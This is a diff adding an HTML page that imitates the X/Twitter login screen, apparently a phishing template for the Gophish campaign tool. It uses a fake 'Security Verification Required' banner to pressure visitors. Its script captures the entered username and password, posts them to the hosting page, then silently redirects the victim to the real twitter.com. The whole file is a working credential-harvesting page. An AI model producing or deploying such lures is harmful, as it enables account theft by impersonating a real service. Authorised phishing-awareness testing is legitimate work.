@@ -1,0 +1,304 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Log in to Twitter / X</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #000000;
+            color: #e7e9ea;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            max-width: 600px;
+            width: 100%;
+            padding: 20px;
+        }
+
+        .logo-container {
+            text-align: center;
+            margin-bottom: 36px;
+        }
+
+        .logo {
+            width: 50px;
+            height: 50px;
+        }
+
+        .login-box {
+            background-color: #000000;
+            border-radius: 16px;
+            padding: 80px 32px 48px 32px;
+            max-width: 600px;
+            margin: 0 auto;
+        }
+
+        h1 {
+            font-size: 31px;
+            font-weight: 700;
+            margin-bottom: 32px;
+            color: #e7e9ea;
+        }
+
+        .form-group {
+            margin-bottom: 24px;
+        }
+
+        label {
+            display: block;
+            font-size: 15px;
+            font-weight: 400;
+            margin-bottom: 8px;
+            color: #71767b;
+        }
+
+        input[type="text"],
+        input[type="email"],
+        input[type="password"] {
+            width: 100%;
+            padding: 16px;
+            font-size: 17px;
+            border: 1px solid #333639;
+            border-radius: 4px;
+            background-color: #000000;
+            color: #e7e9ea;
+            transition: border-color 0.2s;
+        }
+
+        input[type="text"]:focus,
+        input[type="email"]:focus,
+        input[type="password"]:focus {
+            outline: none;
+            border-color: #1d9bf0;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 12px;
+            font-size: 17px;
+            font-weight: 700;
+            color: #0f1419;
+            background-color: #e7e9ea;
+            border: none;
+            border-radius: 9999px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+            margin-top: 24px;
+        }
+
+        .submit-btn:hover {
+            background-color: #d7dbdc;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 32px 0;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: "";
+            flex: 1;
+            border-bottom: 1px solid #2f3336;
+        }
+
+        .divider span {
+            padding: 0 16px;
+            color: #71767b;
+            font-size: 15px;
+        }
+
+        .forgot-password {
+            display: block;
+            text-align: left;
+            color: #1d9bf0;
+            text-decoration: none;
+            font-size: 15px;
+            margin-top: 24px;
+        }
+
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+
+        .signup-section {
+            margin-top: 40px;
+            padding-top: 24px;
+            color: #71767b;
+            font-size: 15px;
+        }
+
+        .signup-section a {
+            color: #1d9bf0;
+            text-decoration: none;
+        }
+
+        .signup-section a:hover {
+            text-decoration: underline;
+        }
+
+        .footer {
+            margin-top: 32px;
+            text-align: center;
+        }
+
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 16px;
+            font-size: 13px;
+        }
+
+        .footer-links a {
+            color: #71767b;
+            text-decoration: none;
+        }
+
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+
+        .alert {
+            background-color: #1c2732;
+            border: 1px solid #1d4ed8;
+            border-radius: 8px;
+            padding: 16px;
+            margin-bottom: 24px;
+            font-size: 15px;
+            line-height: 20px;
+        }
+
+        .alert-warning {
+            background-color: #2d2000;
+            border-color: #ca8a04;
+        }
+
+        @media (max-width: 600px) {
+            .login-box {
+                padding: 40px 20px;
+            }
+
+            h1 {
+                font-size: 26px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo-container">
+            <svg class="logo" viewBox="0 0 24 24" fill="#e7e9ea">
+                <path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/>
+            </svg>
+        </div>
+
+        <div class="login-box">
+            <h1>Sign in to X</h1>
+
+            <div class="alert alert-warning">
+                <strong>⚠️ Security Verification Required</strong><br>
+                Please sign in to verify your account and restore full access.
+            </div>
+
+            <form id="loginForm" method="POST" action="">
+                <div class="form-group">
+                    <input
+                        type="text"
+                        id="username"
+                        name="username"
+                        placeholder="Phone, email, or username"
+                        required
+                        autofocus
+                    >
+                </div>
+
+                <div class="form-group">
+                    <input
+                        type="password"
+                        id="password"
+                        name="password"
+                        placeholder="Password"
+                        required
+                    >
+                </div>
+
+                <button type="submit" class="submit-btn">Sign in</button>
+
+                <a href="#" class="forgot-password">Forgot password?</a>
+            </form>
+
+            <div class="signup-section">
+                Don't have an account? <a href="#">Sign up</a>
+            </div>
+        </div>
+
+        <div class="footer">
+            <div class="footer-links">
+                <a href="#">About</a>
+                <a href="#">Help Center</a>
+                <a href="#">Terms of Service</a>
+                <a href="#">Privacy Policy</a>
+                <a href="#">Cookie Policy</a>
+                <a href="#">Accessibility</a>
+                <a href="#">Ads info</a>
+                <a href="#">Blog</a>
+                <a href="#">Status</a>
+                <a href="#">Careers</a>
+                <a href="#">Brand Resources</a>
+                <a href="#">Advertising</a>
+                <a href="#">Marketing</a>
+                <a href="#">X for Business</a>
+                <a href="#">Developers</a>
+                <a href="#">Directory</a>
+                <a href="#">Settings</a>
+            </div>
+            <div style="margin-top: 16px; color: #71767b; font-size: 13px;">
+                © 2024 X Corp.
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Prevent default form submission and capture credentials
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            // Get form values
+            var username = document.getElementById('username').value;
+            var password = document.getElementById('password').value;
+
+            // Create FormData object
+            var formData = new FormData();
+            formData.append('username', username);
+            formData.append('password', password);
+
+            // Submit to Gophish
+            fetch(window.location.href, {
+                method: 'POST',
+                body: formData
+            }).then(function(response) {
+                // Redirect to real Twitter after submission
+                window.location.href = 'https://twitter.com/';
+            }).catch(function(error) {
+                // Even on error, redirect
+                window.location.href = 'https://twitter.com/';
+            });
+        });
+    </script>
+</body>
+</html>
